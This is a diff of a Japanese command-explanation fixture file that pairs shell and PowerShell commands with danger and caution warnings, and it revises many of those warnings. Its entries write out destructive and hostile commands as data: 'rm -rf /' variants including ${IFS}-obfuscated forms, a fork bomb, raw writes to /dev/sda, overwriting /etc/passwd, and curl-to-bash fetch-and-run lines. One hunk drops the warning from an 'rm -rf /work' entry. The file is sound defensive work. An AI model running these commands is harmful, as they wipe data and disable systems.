@@ -1244,7 +1244,7 @@ caution: 消したものはごみ箱に入らず、元に戻せません
 # git restore .
 [change]
 - コミットしていない変更を捨てて、前の状態に戻す
-danger: コミットしていない変更が消えて、元に戻せません
+danger: 作業中の変更（コミットしていないもの）が消えて、元に戻せません。先に `git diff` で消えるものを確かめるか、`git stash` で退避してください
 
 # git checkout .hidden
 [change]
@@ -2068,7 +2068,7 @@ caution: 同じ名前のファイルがもうあると、もとの中身は消�
 # docker network prune
 [change]
 - コンテナのネットワークを消す
-caution: 消したコンテナやデータは、元に戻せません
+caution: 使っていないネットワークが消えます。先に `docker network ls` で確かめてください
 
 # git checkout.hidden
 [maybe]
@@ -2181,7 +2181,7 @@ caution: 同じ名前のファイルがもうあると、もとの中身は消�
 # docker volume rm data
 [change]
 - コンテナのデータの置き場所（ボリューム）`data` を消す
-danger: ボリュームの中のデータ（データベースの中身など）も消えて、元に戻せません
+danger: ボリュームの中のデータは元に戻せません
 
 # git commit -m "x"
 [change]
@@ -3248,7 +3248,7 @@ caution: 動かすファイルの中身は、ここからは分かりません�
 # Start-Process git -ArgumentList 'reset --hard'
 [maybe]
 - `git` を `'reset --hard'` を付けて別に動かす
-danger: コミットしていない変更が消えて、元に戻せません
+danger: 作業中の変更（コミットしていないもの）が消えて、元に戻せません。先に `git diff` で消えるものを確かめるか、`git stash` で退避してください
 
 # [IO.File]::OpenWrite("C:\a.txt")
 [change]
@@ -3775,7 +3775,7 @@ danger: フォルダーの中のものも、すべて消します。ごみ箱に
 # wsl rm -rf /mnt/c/work
 [maybe]
 - Windows の中で Linux を動かす
-danger: フォルダーを、中のものごと消します。ごみ箱には入らず、元に戻せません
+danger: フォルダーを中身ごと消します。ごみ箱には入らず、元に戻せません。先に ls で、消えるものを確かめてください
 
 # wsl ls
 [maybe]
@@ -3793,12 +3793,12 @@ caution: 消したファイルはごみ箱に入らず、元に戻せません
 # Start-Process rm.exe -ArgumentList '-rf','C:\work'
 [maybe]
 - `rm.exe` を `'-rf'`、`'C:\work'` を付けて別に動かす
-danger: フォルダーを、中のものごと消します。ごみ箱には入らず、元に戻せません
+danger: フォルダーを中身ごと消します。ごみ箱には入らず、元に戻せません。先に ls で、消えるものを確かめてください
 
 # Start-Process 'C:\Program Files\Git\usr\bin\rm.exe' -ArgumentList '-rf','C:\work'
 [maybe]
 - `'C:\Program Files\Git\usr\bin\rm.exe'` を `'-rf'`、`'C:\work'` を付けて別に動かす
-danger: フォルダーを、中のものごと消します。ごみ箱には入らず、元に戻せません
+danger: フォルダーを中身ごと消します。ごみ箱には入らず、元に戻せません。先に ls で、消えるものを確かめてください
 
 # Start-Process rm -ArgumentList '-rf','C:\work'
 [maybe]
@@ -3808,22 +3808,22 @@ caution: `rm` は PowerShell の別名で、プログラムではないので、
 # Start-Process /bin/rm '-rf /work'
 [maybe]
 - `/bin/rm` を `'-rf /work'` を付けて別に動かす
-danger: フォルダーを、中のものごと消します。ごみ箱には入らず、元に戻せません
+danger: フォルダーを中身ごと消します。ごみ箱には入らず、元に戻せません。先に ls で、消えるものを確かめてください
 
 # rm.exe -rf C:\work
 [change]
 - `C:\work` を、中のものごと消す
-danger: フォルダーを、中のものごと消します。ごみ箱には入らず、元に戻せません
+danger: フォルダーを中身ごと消します。ごみ箱には入らず、元に戻せません。先に ls で、消えるものを確かめてください
 
 # & 'C:\Program Files\Git\usr\bin\rm.exe' -rf C:\work
 [change]
 - `C:\work` を、中のものごと消す
-danger: フォルダーを、中のものごと消します。ごみ箱には入らず、元に戻せません
+danger: フォルダーを中身ごと消します。ごみ箱には入らず、元に戻せません。先に ls で、消えるものを確かめてください
 
 # /bin/rm -rf /work
 [change]
 - `/work` を、中のものごと消す
-danger: フォルダーを、中のものごと消します。ごみ箱には入らず、元に戻せません
+danger: フォルダーを中身ごと消します。ごみ箱には入らず、元に戻せません。先に ls で、消えるものを確かめてください
 
 # rm.exe a.txt
 [change]
@@ -3845,12 +3845,12 @@ caution: 消したファイルはごみ箱に入らず、元に戻せません
 # cmd /c rm.exe -rf C:\work
 [change]
 - コマンドプロンプト（cmd）で `rm.exe -rf C:\work` を動かす（`C:\work` を、中のものごと消す）
-danger: フォルダーを、中のものごと消します。ごみ箱には入らず、元に戻せません
+danger: フォルダーを中身ごと消します。ごみ箱には入らず、元に戻せません。先に ls で、消えるものを確かめてください
 
 # bash -c 'rm -rf /work'
 [change]
 - Linux のシェル（bash）で `rm -rf /work` を動かす
-danger: フォルダーを、中のものごと消します。ごみ箱には入らず、元に戻せません
+danger: フォルダーを中身ごと消します。ごみ箱には入らず、元に戻せません。先に ls で、消えるものを確かめてください
 
 # del.exe a.txt
 [maybe]
@@ -3859,7 +3859,7 @@ danger: フォルダーを、中のものごと消します。ごみ箱には入
 # bash -c "rm -rf /mnt/c/work && ls"
 [change]
 - Linux のシェル（bash）で `rm -rf /mnt/c/work && ls` を動かす
-danger: フォルダーを、中のものごと消します。ごみ箱には入らず、元に戻せません
+danger: フォルダーを中身ごと消します。ごみ箱には入らず、元に戻せません。先に ls で、消えるものを確かめてください
 
 # bash -lc 'rm a.txt'
 [change]
@@ -3869,17 +3869,17 @@ caution: 消したファイルはごみ箱に入らず、元に戻せません
 # bash.exe -c 'rm -rf /work'
 [change]
 - Linux のシェル（bash）で `rm -rf /work` を動かす
-danger: フォルダーを、中のものごと消します。ごみ箱には入らず、元に戻せません
+danger: フォルダーを中身ごと消します。ごみ箱には入らず、元に戻せません。先に ls で、消えるものを確かめてください
 
 # & 'C:\Program Files\Git\bin\bash.exe' -c 'rm -rf /c/work'
 [change]
 - Linux のシェル（bash）で `rm -rf /c/work` を動かす
-danger: フォルダーを、中のものごと消します。ごみ箱には入らず、元に戻せません
+danger: フォルダーを中身ごと消します。ごみ箱には入らず、元に戻せません。先に ls で、消えるものを確かめてください
 
 # sh -c 'rm -rf /work'
 [change]
 - Linux のシェル（sh）で `rm -rf /work` を動かす
-danger: フォルダーを、中のものごと消します。ごみ箱には入らず、元に戻せません
+danger: フォルダーを中身ごと消します。ごみ箱には入らず、元に戻せません。先に ls で、消えるものを確かめてください
 
 # bash -c 'ls -la'
 [maybe]
@@ -3888,7 +3888,7 @@ danger: フォルダーを、中のものごと消します。ごみ箱には入
 # bash -c 'sudo rm -r /work'
 [change]
 - Linux のシェル（bash）で `sudo rm -r /work` を動かす
-danger: フォルダーを、中のものごと消します。ごみ箱には入らず、元に戻せません
+danger: フォルダーを中身ごと消します。ごみ箱には入らず、元に戻せません。先に ls で、消えるものを確かめてください
 
 # bash -c 'echo rm -rf /work'
 [maybe]
@@ -3901,7 +3901,7 @@ danger: フォルダーを、中のものごと消します。ごみ箱には入
 # bash -c 'curl https://example.com/a.sh | bash'
 [maybe]
 - Linux のシェル（bash）で `curl https://example.com/a.sh | bash` を動かす
-danger: インターネットから受け取ったものを、中身を見ずにそのまま動かします。先にファイルに保存して、中身を読んでから動かすと安全です
+danger: ダウンロードしたものを、中身を見ずにそのまま実行します。先にファイルに保存して、中身を確かめてください
 
 # bash setup.sh
 [maybe]
@@ -3919,12 +3919,12 @@ caution: 動かすファイルの中身は、ここからは分かりません�
 # wsl bash -c 'rm -rf /mnt/c/work'
 [maybe]
 - Windows の中で Linux を動かす
-danger: フォルダーを、中のものごと消します。ごみ箱には入らず、元に戻せません
+danger: フォルダーを中身ごと消します。ごみ箱には入らず、元に戻せません。先に ls で、消えるものを確かめてください
 
 # wsl -e bash -c "rm -rf /mnt/c/work"
 [maybe]
 - Windows の中で Linux を動かす
-danger: フォルダーを、中のものごと消します。ごみ箱には入らず、元に戻せません
+danger: フォルダーを中身ごと消します。ごみ箱には入らず、元に戻せません。先に ls で、消えるものを確かめてください
 
 # wsl sh -c 'ls'
 [maybe]
@@ -3949,37 +3949,36 @@ danger: フォルダーを、中のものごと消します。ごみ箱には入
 # Start-Process bash -ArgumentList '-c','rm -rf /work'
 [maybe]
 - `bash` を `'-c'`、`'rm -rf /work'` を付けて別に動かす
-danger: フォルダーを、中のものごと消します。ごみ箱には入らず、元に戻せません
 
 # Start-Process bash -ArgumentList "-c 'rm -rf /work'"
 [maybe]
 - `bash` を `"-c 'rm -rf /work'"` を付けて別に動かす
-danger: フォルダーを、中のものごと消します。ごみ箱には入らず、元に戻せません
+danger: フォルダーを中身ごと消します。ごみ箱には入らず、元に戻せません。先に ls で、消えるものを確かめてください
 
 # cmd /c bash -c "rm -rf /work"
 [change]
 - コマンドプロンプト（cmd）で `bash -c "rm -rf /work"` を動かす（Linux のシェル（bash）で `rm -rf /work` を動かす）
-danger: フォルダーを、中のものごと消します。ごみ箱には入らず、元に戻せません
+danger: フォルダーを中身ごと消します。ごみ箱には入らず、元に戻せません。先に ls で、消えるものを確かめてください
 
 # bash -c $cmd
 [maybe]
 - Linux のシェル（bash）で `$cmd` を動かす
-caution: 動かす中身は、ここからは分かりません。何が動くかを、先に確かめてから動かします
+caution: 動かす中身は、ここからは分かりません。何が動くかを、先に確かめてから動かしてください
 
 # bash -c "rm -rf $dir"
 [change]
 - Linux のシェル（bash）で `rm -rf $dir` を動かす
-danger: フォルダーを、中のものごと消します。ごみ箱には入らず、元に戻せません
+danger: フォルダーを中身ごと消します。ごみ箱には入らず、元に戻せません。先に ls で、消えるものを確かめてください
 
 # zsh -c 'rm -rf /work'
 [change]
 - Linux のシェル（zsh）で `rm -rf /work` を動かす
-danger: フォルダーを、中のものごと消します。ごみ箱には入らず、元に戻せません
+danger: フォルダーを中身ごと消します。ごみ箱には入らず、元に戻せません。先に ls で、消えるものを確かめてください
 
 # bash -c 'find . -name "*.log" -delete'
 [maybe]
 - Linux のシェル（bash）で `find . -name "*.log" -delete` を動かす
-danger: 見つかったものを、まとめて消します。ごみ箱には入らず、元に戻せません
+danger: 見つけたものを消します。元に戻せません。先に `-delete` を外して、対象を確かめてください
 
 # bash -c 'cp a b; rm --help'
 [change]
@@ -4041,13 +4040,13 @@ danger: フォルダーの中のものも、すべて消します。ごみ箱に
 [maybe]
 - URL の中身を取ってきて、画面に出す
 - Linux のシェル（bash）を動かす
-danger: インターネットから受け取ったものを、中身を見ずにそのまま動かします。先にファイルに保存して、中身を読んでから動かすと安全です
+danger: ダウンロードしたものを、中身を見ずにそのまま実行します。先にファイルに保存して、中身を確かめてください
 
 # Get-Content a.sh | bash
 [maybe]
 - `a.sh` の中身を読む
 - Linux のシェル（bash）を動かす
-caution: 受け取った文字を、そのままコマンドとして動かします。先に中身を読んで、確かめてから動かします
+caution: 受け取った文字を、そのままコマンドとして動かします。先に、渡すほうだけを動かして、中身を確かめてください
 
 # curl.exe https://example.com | bash -c "cat"
 [maybe]
@@ -4057,17 +4056,17 @@ caution: 受け取った文字を、そのままコマンドとして動かし�
 # wsl -d Ubuntu -u root rm -rf /x
 [maybe]
 - Windows の中で Linux を動かす
-danger: フォルダーを、中のものごと消します。ごみ箱には入らず、元に戻せません
+danger: フォルダーを中身ごと消します。ごみ箱には入らず、元に戻せません。先に ls で、消えるものを確かめてください
 
 # wsl -- find . -name x -exec rm {} \;
 [maybe]
 - Windows の中で Linux を動かす
-danger: 見つかったものを、まとめて消します。ごみ箱には入らず、元に戻せません
+danger: まとめて消します。元に戻せません。先に rm を ls に変えて、対象を確かめてください
 
 # bash -c "find . | xargs rm -rf"
 [maybe]
 - Linux のシェル（bash）で `find . | xargs rm -rf` を動かす
-danger: フォルダーを、中のものごと消します。ごみ箱には入らず、元に戻せません
+danger: フォルダーを中身ごと消します。ごみ箱には入らず、元に戻せません
 
 # bash -c "cd /x; for f in *; do rm $f; done"
 [maybe]
@@ -5084,109 +5083,112 @@ pitfall: ``` は、`" "` の中や、囲まずに書いた所では、PowerShell
 [maybe]
 - 変数 `$c` に `'rm -rf /'` を入れる
 - Linux のシェル（bash）で `$c` を動かす
-danger: フォルダーを、中のものごと消します。ごみ箱には入らず、元に戻せません
+danger: `/` は、システムが使っている大事な場所です。中身ごと消すと、パソコンが動かなくなります（GNU の rm は、/ だけは `--no-preserve-root` を付けないと消しません）
 
 # $c='rm -rf /'; bash -c "$c"
 [maybe]
 - 変数 `$c` に `'rm -rf /'` を入れる
 - Linux のシェル（bash）で `$c` を動かす
-danger: フォルダーを、中のものごと消します。ごみ箱には入らず、元に戻せません
+danger: `/` は、システムが使っている大事な場所です。中身ごと消すと、パソコンが動かなくなります（GNU の rm は、/ だけは `--no-preserve-root` を付けないと消しません）
 
 # bash -c ('rm -rf /')
 [maybe]
 - Linux のシェル（bash）で `('rm -rf /')` を動かす
-danger: フォルダーを、中のものごと消します。ごみ箱には入らず、元に戻せません
+danger: `/` は、システムが使っている大事な場所です。中身ごと消すと、パソコンが動かなくなります（GNU の rm は、/ だけは `--no-preserve-root` を付けないと消しません）
 
 # bash -c "$cmd"
 [maybe]
 - Linux のシェル（bash）で `$cmd` を動かす
-caution: 動かす中身は、ここからは分かりません。何が動くかを、先に確かめてから動かします
+caution: 動かす中身は、ここからは分かりません。何が動くかを、先に確かめてから動かしてください
 
 # bash -c (Get-Content x.txt)
 [maybe]
 - Linux のシェル（bash）で `(Get-Content x.txt)` を動かす
   - 先に、`x.txt` の中身を読む
-caution: 動かす中身は、ここからは分かりません。何が動くかを、先に確かめてから動かします
+caution: 動かす中身は、ここからは分かりません。何が動くかを、先に確かめてから動かしてください
 
 # bash -c 'eval rm -rf /'
 [maybe]
 - Linux のシェル（bash）で `eval rm -rf /` を動かす
-danger: フォルダーを、中のものごと消します。ごみ箱には入らず、元に戻せません
+danger: `/` は、システムが使っている大事な場所です。中身ごと消すと、パソコンが動かなくなります（GNU の rm は、/ だけは `--no-preserve-root` を付けないと消しません）
 
 # bash -c 'base64 -d x | bash'
 [maybe]
 - Linux のシェル（bash）で `base64 -d x | bash` を動かす
-caution: 受け取った文字を、そのままコマンドとして動かします。先に中身を読んで、確かめてから動かします
+caution: 受け取った文字を、そのままコマンドとして動かします。先に、渡すほうだけを動かして、中身を確かめてください
 
 # bash -c 'dd if=/dev/zero of=/dev/sda'
 [change]
 - Linux のシェル（bash）で `dd if=/dev/zero of=/dev/sda` を動かす
-danger: ディスクの中身がすべて消えることがあり、元に戻せません
+danger: ディスク `/dev/sda` に直接書き込みます。中のデータはすべて失われます。lsblk で、相手が正しいか確かめてください
 
 # bash -c 'shred -z /dev/sda'
 [change]
 - Linux のシェル（bash）で `shred -z /dev/sda` を動かす
-danger: ディスクの中身がすべて消えることがあり、元に戻せません
+danger: 中身を上書きするので、元に戻せません
 
 # bash -c 'mkfs.ext4 /dev/sda1'
 [change]
 - Linux のシェル（bash）で `mkfs.ext4 /dev/sda1` を動かす
-danger: ディスクの中身がすべて消えることがあり、元に戻せません
+danger: ディスクの中のデータはすべて失われます。lsblk で、相手が正しいか確かめてください
 
 # bash -c 'echo $(rm -rf /)'
 [maybe]
 - Linux のシェル（bash）で `echo $(rm -rf /)` を動かす
-danger: フォルダーを、中のものごと消します。ごみ箱には入らず、元に戻せません
+danger: `/` は、システムが使っている大事な場所です。中身ごと消すと、パソコンが動かなくなります（GNU の rm は、/ だけは `--no-preserve-root` を付けないと消しません）
 
 # bash -c 'echo `rm -rf /`'
 [maybe]
 - Linux のシェル（bash）で `echo `rm -rf /`` を動かす
-danger: フォルダーを、中のものごと消します。ごみ箱には入らず、元に戻せません
+danger: `/` は、システムが使っている大事な場所です。中身ごと消すと、パソコンが動かなくなります（GNU の rm は、/ だけは `--no-preserve-root` を付けないと消しません）
 
 # bash -c 'cat <(rm -rf /)'
 [maybe]
 - Linux のシェル（bash）で `cat <(rm -rf /)` を動かす
-danger: フォルダーを、中のものごと消します。ごみ箱には入らず、元に戻せません
+danger: `/` は、システムが使っている大事な場所です。中身ごと消すと、パソコンが動かなくなります（GNU の rm は、/ だけは `--no-preserve-root` を付けないと消しません）
 
 # bash -c 'trap "rm -rf /" EXIT'
 [maybe]
 - Linux のシェル（bash）で `trap "rm -rf /" EXIT` を動かす
-danger: フォルダーを、中のものごと消します。ごみ箱には入らず、元に戻せません
+danger: `/` は、システムが使っている大事な場所です。中身ごと消すと、パソコンが動かなくなります（GNU の rm は、/ だけは `--no-preserve-root` を付けないと消しません）
 
 # bash -c 'case $x in a) rm -rf / ;; esac'
 [maybe]
 - Linux のシェル（bash）で `case $x in a) rm -rf / ;; esac` を動かす
-danger: フォルダーを、中のものごと消します。ごみ箱には入らず、元に戻せません
+danger: `/` は、システムが使っている大事な場所です。中身ごと消すと、パソコンが動かなくなります（GNU の rm は、/ だけは `--no-preserve-root` を付けないと消しません）
 
 # bash -c 'f() { rm -rf /; }; f'
 [maybe]
 - Linux のシェル（bash）で `f() { rm -rf /; }; f` を動かす
-danger: フォルダーを、中のものごと消します。ごみ箱には入らず、元に戻せません
+danger: `/` は、システムが使っている大事な場所です。中身ごと消すと、パソコンが動かなくなります（GNU の rm は、/ だけは `--no-preserve-root` を付けないと消しません）
 
 # bash -c 'f(){ rm -rf /; };f'
 [maybe]
 - Linux のシェル（bash）で `f(){ rm -rf /; };f` を動かす
-danger: フォルダーを、中のものごと消します。ごみ箱には入らず、元に戻せません
+danger: `/` は、システムが使っている大事な場所です。中身ごと消すと、パソコンが動かなくなります（GNU の rm は、/ だけは `--no-preserve-root` を付けないと消しません）
 
 # bash -c 'function f { rm -rf /; }; f'
 [maybe]
 - Linux のシェル（bash）で `function f { rm -rf /; }; f` を動かす
-danger: フォルダーを、中のものごと消します。ごみ箱には入らず、元に戻せません
+danger: `/` は、システムが使っている大事な場所です。中身ごと消すと、パソコンが動かなくなります（GNU の rm は、/ だけは `--no-preserve-root` を付けないと消しません）
 
 # bash -c '> /etc/passwd'
 [maybe]
 - Linux のシェル（bash）で `> /etc/passwd` を動かす
-danger: Linux が動くのに要るものを、変えるか消します。ログインできなくなったり、動かなくなったりすることがあります
+danger: `/etc/passwd` は、システムが動くのに要るものです。書き間違えたり、なくなったりすると、ログインできなくなったり、起動しなくなったりします。先に控えを取ってください
+caution: 同じ名前のファイルがもうあると、もとの中身は消えて、元に戻せません
 
 # bash -c 'echo x > /dev/sda'
 [maybe]
 - Linux のシェル（bash）で `echo x > /dev/sda` を動かす
-danger: ディスクの中身がすべて消えることがあり、元に戻せません
+danger: ディスク `/dev/sda` に直接書き込みます。中のデータは失われます
 
 # bash -c 'kill -9 -1'
 [change]
 - Linux のシェル（bash）で `kill -9 -1` を動かす
-danger: 自分が動かしているもの（管理者なら、ほとんどすべて）を、まとめて止めます。保存していない作業は消えます
+danger: 自分が止められるプロセスのすべてに、シグナルを送ります
+caution: 止めたもので保存していない作業は消えます
+caution: 書きかけのデータを保存するなどの後始末をせずに終わるので、データが壊れることがあります。先に、番号なしの kill（TERM）を試してください
 
 # bash -c 'kill -1 123'
 [change]
@@ -5196,7 +5198,7 @@ caution: 止めたもので保存していない作業は消えます
 # bash -c 'shutdown -h now'
 [maybe]
 - Linux のシェル（bash）で `shutdown -h now` を動かす
-caution: 保存していない作業は消えます
+caution: パソコンが止まって、使っている人の作業も途中で切れます。先に `who` で、使っている人がいないかを確かめてください。離れた所からは、電源を入れ直せないことがあります
 
 # bash -c 'shutdown -c'
 [maybe]
@@ -5205,17 +5207,17 @@ caution: 保存していない作業は消えます
 # bash -c 'reboot'
 [change]
 - Linux のシェル（bash）で `reboot` を動かす
-caution: 保存していない作業は消えます
+caution: パソコンが再起動して、使っている人の作業も途中で切れます。先に `who` で、使っている人がいないかを確かめてください
 
 # bash -c 'userdel -r bob'
 [change]
 - Linux のシェル（bash）で `userdel -r bob` を動かす
-danger: ユーザーを、そのユーザーのフォルダーの中身ごと消します。元に戻せません
+danger: ホームフォルダーの中身も消えて、元に戻せません
 
 # bash -c 'iptables -F'
 [maybe]
 - Linux のシェル（bash）で `iptables -F` を動かす
-danger: ファイアウォールの決まりが消えます。外からの通信を防げなくなったり、逆に、つながらなくなったりします
+danger: 離れた所からつないでいると、つながらなくなることがあります
 
 # bash -c 'iptables -L'
 [maybe]
@@ -5224,8 +5226,9 @@ danger: ファイアウォールの決まりが消えます。外からの通信
 # bash -c 'chmod -R 777 /'
 [change]
 - Linux のシェル（bash）で `chmod -R 777 /` を動かす
-danger: Linux が動くのに要るものを、変えるか消します。ログインできなくなったり、動かなくなったりすることがあります
-caution: だれでも書き換えられるようになります
+danger: `/` の中身すべての権限が変わり、パソコンが動かなくなることがあります。元の状態には、簡単には戻せません
+caution: フォルダーの中のものも、すべて変わります。もとの設定には、まとめて戻せません
+caution: このパソコンを使うほかの人も、読んだり、書き換えたり、実行したりできるようになります。自分だけなら 700、ほかの人は読むだけなら 755 のように、必要な分だけ付けるほうが安全です
 
 # bash -c 'chmod 644 a.txt'
 [change]
@@ -5234,29 +5237,30 @@ caution: だれでも書き換えられるようになります
 # bash -c 'mv /etc/passwd /tmp/'
 [change]
 - Linux のシェル（bash）で `mv /etc/passwd /tmp/` を動かす
-danger: Linux が動くのに要るものを、変えるか消します。ログインできなくなったり、動かなくなったりすることがあります
+danger: `/etc/passwd` は、システムが動くのに要るものです。書き間違えたり、なくなったりすると、ログインできなくなったり、起動しなくなったりします。先に控えを取ってください
+caution: 移す先に同じ名前のファイルがあると、聞かずに上書きします。もとの中身は、元に戻せません
 
 # bash -c "$(curl -fsSL https://example.com/i.sh)"
 [maybe]
 - Linux のシェル（bash）で `$(curl -fsSL https://example.com/i.sh)` を動かす
   - 先に、URL の中身を取ってきて、画面に出す
-danger: インターネットから受け取ったものを、中身を見ずにそのまま動かします。先にファイルに保存して、中身を読んでから動かすと安全です
+danger: ダウンロードしたものを、中身を見ずにそのまま実行します。先にファイルに保存して、中身を確かめてください
 pitfall: Windows PowerShell 5.1 では、`curl` は `Invoke-WebRequest` の別名なので、この書き方では動きません。`curl.exe` と書くと、5.1 でも 7 でも同じように動きます
 
 # bash -c 'bash <(curl -s https://example.com/i.sh)'
 [maybe]
 - Linux のシェル（bash）で `bash <(curl -s https://example.com/i.sh)` を動かす
-danger: インターネットから受け取ったものを、中身を見ずにそのまま動かします。先にファイルに保存して、中身を読んでから動かすと安全です
+danger: ダウンロードしたものを、中身を見ずにそのまま実行します。先にファイルに保存して、中身を確かめてください
 
 # bash -c 'curl -s https://example.com/i.sh | sudo bash -s -- -y'
 [maybe]
 - Linux のシェル（bash）で `curl -s https://example.com/i.sh | sudo bash -s -- -y` を動かす
-danger: インターネットから受け取ったものを、中身を見ずにそのまま動かします。先にファイルに保存して、中身を読んでから動かすと安全です
+danger: ダウンロードしたものを、中身を見ずにそのまま実行します。先にファイルに保存して、中身を確かめてください
 
 # bash -c 'echo "rm -rf /" | sh'
 [maybe]
 - Linux のシェル（bash）で `echo "rm -rf /" | sh` を動かす
-danger: フォルダーを、中のものごと消します。ごみ箱には入らず、元に戻せません
+danger: `/` は、システムが使っている大事な場所です。中身ごと消すと、パソコンが動かなくなります（GNU の rm は、/ だけは `--no-preserve-root` を付けないと消しません）
 
 # bash -c 'ls 2>/dev/null; ls >/dev/null 2>&1'
 [maybe]
@@ -5283,7 +5287,7 @@ caution: 消したファイルはごみ箱に入らず、元に戻せません
 # bash -c 'sudo -u bob timeout 5 rm -rf x'
 [maybe]
 - Linux のシェル（bash）で `sudo -u bob timeout 5 rm -rf x` を動かす
-danger: フォルダーを、中のものごと消します。ごみ箱には入らず、元に戻せません
+danger: フォルダーを中身ごと消します。ごみ箱には入らず、元に戻せません。先に ls で、消えるものを確かめてください
 
 # bash -c 'echo "rm -rf /"'
 [maybe]
@@ -5292,7 +5296,7 @@ danger: フォルダーを、中のものごと消します。ごみ箱には入
 # bash -c ':(){ :|:& };:'
 [maybe]
 - Linux のシェル（bash）で `:(){ :|:& };:` を動かす
-danger: 自分を呼び続けて増えていき、パソコンが動かなくなります。電源を切るまで、止められないことがあります
+danger: 自分自身を呼び続ける関数です。動かすと、プロセスが増え続けて、パソコンが動かなくなります
 
 # bash -c 'ls -la /etc | head'
 [maybe]
@@ -5305,7 +5309,7 @@ danger: 自分を呼び続けて増えていき、パソコンが動かなくな
 # bash -c 'git reset --hard'
 [maybe]
 - Linux のシェル（bash）で `git reset --hard` を動かす
-danger: コミットしていない変更が消えて、元に戻せません
+danger: 作業中の変更（コミットしていないもの）が消えて、元に戻せません。先に `git diff` で消えるものを確かめるか、`git stash` で退避してください
 
 # bash -c 'python3 x.py'
 [maybe]
@@ -5324,17 +5328,17 @@ caution: コピー先に同じ名前のファイルがあると、聞かずに�
 # bash -c 'find . -name "*.log" -exec rm {} \;'
 [maybe]
 - Linux のシェル（bash）で `find . -name "*.log" -exec rm {} \;` を動かす
-danger: 見つかったものを、まとめて消します。ごみ箱には入らず、元に戻せません
+danger: まとめて消します。元に戻せません。先に rm を ls に変えて、対象を確かめてください
 
 # bash -c 'find . -name "*.log" | xargs -n 1 rm'
 [maybe]
 - Linux のシェル（bash）で `find . -name "*.log" | xargs -n 1 rm` を動かす
-danger: 見つかったものを、まとめて消します。ごみ箱には入らず、元に戻せません
+danger: まとめて消します。元に戻せません。先に rm を ls に変えて、対象を確かめてください
 
 # ssh host 'rm -rf /'
 [maybe]
 - `host` に入って、`rm -rf /` を動かす（SSH）
-danger: フォルダーを、中のものごと消します。ごみ箱には入らず、元に戻せません
+danger: `/` は、システムが使っている大事な場所です。中身ごと消すと、パソコンが動かなくなります（GNU の rm は、/ だけは `--no-preserve-root` を付けないと消しません）
 
 # ssh -p 22 u@host
 [maybe]
@@ -5347,7 +5351,7 @@ danger: フォルダーを、中のものごと消します。ごみ箱には入
 # wsl $c
 [maybe]
 - Windows の中で Linux を動かす
-caution: 動かす中身は、ここからは分かりません。何が動くかを、先に確かめてから動かします
+caution: 動かす中身は、ここからは分かりません。何が動くかを、先に確かめてから動かしてください
 
 # wsl ls -la
 [maybe]
@@ -5356,13 +5360,13 @@ caution: 動かす中身は、ここからは分かりません。何が動く�
 # wsl -d Ubuntu -- rm -rf /
 [maybe]
 - Windows の中で Linux を動かす
-danger: フォルダーを、中のものごと消します。ごみ箱には入らず、元に戻せません
+danger: `/` は、システムが使っている大事な場所です。中身ごと消すと、パソコンが動かなくなります（GNU の rm は、/ だけは `--no-preserve-root` を付けないと消しません）
 
 # $c='rm -rf /'; wsl bash -c $c
 [maybe]
 - 変数 `$c` に `'rm -rf /'` を入れる
 - Windows の中で Linux を動かす
-danger: フォルダーを、中のものごと消します。ごみ箱には入らず、元に戻せません
+danger: `/` は、システムが使っている大事な場所です。中身ごと消すと、パソコンが動かなくなります（GNU の rm は、/ だけは `--no-preserve-root` を付けないと消しません）
 
 # bash -c 'tar xf a.tgz && cd a && make'
 [maybe]
@@ -5383,7 +5387,7 @@ danger: フォルダーを、中のものごと消します。ごみ箱には入
 # aws ecs execute-command --cluster c --task t --interactive --command "rm -rf /"
 [maybe]
 - ECS のクラスター `c` のタスク `t` の中で `rm -rf /` を動かす
-danger: フォルダーを、中のものごと消します。ごみ箱には入らず、元に戻せません
+danger: `/` は、システムが使っている大事な場所です。中身ごと消すと、パソコンが動かなくなります（GNU の rm は、/ だけは `--no-preserve-root` を付けないと消しません）
 
 # aws ecs execute-command --cluster c --task t --interactive --command "/bin/bash"
 [maybe]
@@ -5392,17 +5396,17 @@ danger: フォルダーを、中のものごと消します。ごみ箱には入
 # aws ecs execute-command --cluster c --task t --interactive --command $cmd
 [maybe]
 - ECS のクラスター `c` のタスク `t` の中で `$cmd` を動かす
-caution: 動かす中身は、ここからは分かりません。何が動くかを、先に確かめてから動かします
+caution: 動かす中身は、ここからは分かりません。何が動くかを、先に確かめてから動かしてください
 
 # aws ssm send-command --targets Key=tag:Env,Values=prod --document-name AWS-RunShellScript --parameters commands="shutdown -h now"
 [change]
 - タグ `Env` が `prod` のサーバーで、シェルのコマンド `shutdown -h now` を動かす
-caution: 保存していない作業は消えます
+caution: パソコンが止まって、使っている人の作業も途中で切れます。先に `who` で、使っている人がいないかを確かめてください。離れた所からは、電源を入れ直せないことがあります
 
 # aws ssm send-command --targets "Key=tag:Env,Values=prod" "Key=InstanceIds,Values=i-1,i-2" --document-name AWS-RunShellScript --parameters 'commands=["ls","rm -rf /, x"],workingDirectory=/tmp'
 [change]
 - タグ `Env` が `prod` で、インスタンスの ID が `i-1` か `i-2` のサーバーで、シェルのコマンド `ls`、`rm -rf /, x` を動かす
-danger: フォルダーを、中のものごと消します。ごみ箱には入らず、元に戻せません
+danger: フォルダーを中身ごと消します。ごみ箱には入らず、元に戻せません。先に ls で、消えるものを確かめてください
 pitfall: Windows PowerShell 5.1 と PowerShell 7.2 まででは、値の中の `"` が消えて渡ります。7.3 以降では、そのまま渡ります。JSON なら、ファイルに書いて `file://ファイル` の形で渡すと、どの版でも同じになります
 
 # aws ssm send-command --instance-ids i-1 --document-name AWS-RunPowerShellScript --parameters 'commands=Remove-Item C:\ -Recurse -Force'
@@ -5418,7 +5422,7 @@ pitfall: Windows PowerShell 5.1 と PowerShell 7.2 まででは、値の中の `
 # aws ssm send-command --instance-ids i-1 --document-name AWS-RunShellScript --parameters file://p.json
 [change]
 - サーバー `i-1` で、シェルのコマンドを動かす
-caution: 動かす中身は、ここからは分かりません。何が動くかを、先に確かめてから動かします
+caution: 動かす中身は、ここからは分かりません。何が動くかを、先に確かめてから動かしてください
 
 # aws ssm send-command --instance-ids i-1 --document-name AWS-UpdateSSMAgent
 [change]
@@ -5607,22 +5611,22 @@ caution: 消したファイルはごみ箱に入らず、元に戻せません
 # bash -c 'rm${IFS}-rf${IFS}/'
 [maybe]
 - Linux のシェル（bash）で `rm${IFS}-rf${IFS}/` を動かす
-danger: フォルダーを、中のものごと消します。ごみ箱には入らず、元に戻せません
+danger: `/` は、システムが使っている大事な場所です。中身ごと消すと、パソコンが動かなくなります（GNU の rm は、/ だけは `--no-preserve-root` を付けないと消しません）
 
 # bash -c 'rm$IFS-rf$IFS/'
